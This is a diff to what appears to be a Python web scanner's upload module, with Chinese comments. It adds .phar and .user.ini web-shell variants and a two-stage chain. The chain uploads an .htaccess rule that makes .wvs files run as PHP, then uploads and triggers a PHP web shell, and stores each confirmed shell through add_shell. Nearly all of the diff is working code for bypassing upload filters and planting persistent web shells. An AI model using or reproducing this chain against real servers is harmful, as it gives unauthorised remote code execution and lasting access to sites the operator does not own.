@@ -44,6 +44,8 @@ VARIANTS = [
     ("wvs.php.", PHP_SHELL, "image/png"),
     ("wvs.jsp", JSP_SHELL, "image/jpeg"),
     (".htaccess", "AddType application/x-httpd-php .wvs\n", "text/plain"),
+    ("wvs.phar", PHP_SHELL, "application/octet-stream"),
+    (".user.ini", "auto_prepend_file=wvs.png\n", "text/plain"),
 ]
 
 SHELL_SNIFF = [
@@ -137,6 +139,10 @@ class UploadScanner(BaseScanner):
                      tag=f"upload-form:{field}")
             return
 
+        # v14: 两段式链 —— 先投 .htaccess 把 .wvs 映射为 PHP，再传 .wvs 并访问
+        if self._two_stage(action, field, extra):
+            return
+
         for filename, content, ctype in VARIANTS:
             data = dict(extra)
             files = {field: (filename, content.encode(), ctype)}
@@ -181,6 +187,36 @@ class UploadScanner(BaseScanner):
                                   f"status={r.status_code}",
                          url=action, confidence="疑似")
                 return
+
+    def _two_stage(self, action, field, extra):
+        """两段式上传：.htaccess 改解析规则 + 同名扩展名亲族文件。
+
+        很多环境只允许上传 .jpg 之类扩展名，但念不住允许 .htaccess；
+        把 .wvs 声明成 PHP 后再传脚本，比猜扩展名稳得多。
+        """
+        ht = self.post(action, data=dict(extra),
+                       files={field: (".htaccess",
+                                      b"AddType application/x-httpd-php .wvs\n",
+                                      "text/plain")})
+        if ht is None or ht.status_code >= 400:
+            return False
+        sh = self.post(action, data=dict(extra),
+                       files={field: ("wvs_chain.wvs", PHP_SHELL.encode(),
+                                      "application/octet-stream")})
+        if sh is None or sh.status_code >= 400:
+            return False
+        for cand in self._candidates(sh.text or "", "wvs_chain.wvs"):
+            rr = self.get(cand)
+            if rr and MARK in (rr.text or ""):
+                log("VULN", f"[上传-RCE] 两段式链命中 {cand}")
+                self.add("文件上传", "CRITICAL",
+                         "两段式上传链成功：.htaccess 改写解析规则 + .wvs WebShell 执行",
+                         evidence=f"upload={action}\nhtaccess=200\nshell={cand}\n{MARK} 命中",
+                         url=cand, confidence="确认")
+                self.ctx.store.add_shell(cand, "upload-htaccess-chain",
+                                         note=f".htaccess + .wvs @ {action}")
+                return True
+        return False
 
     def _candidates(self, body, filename):
         """从响应里抽取文件可访问地址 + 常见猜测路径。"""
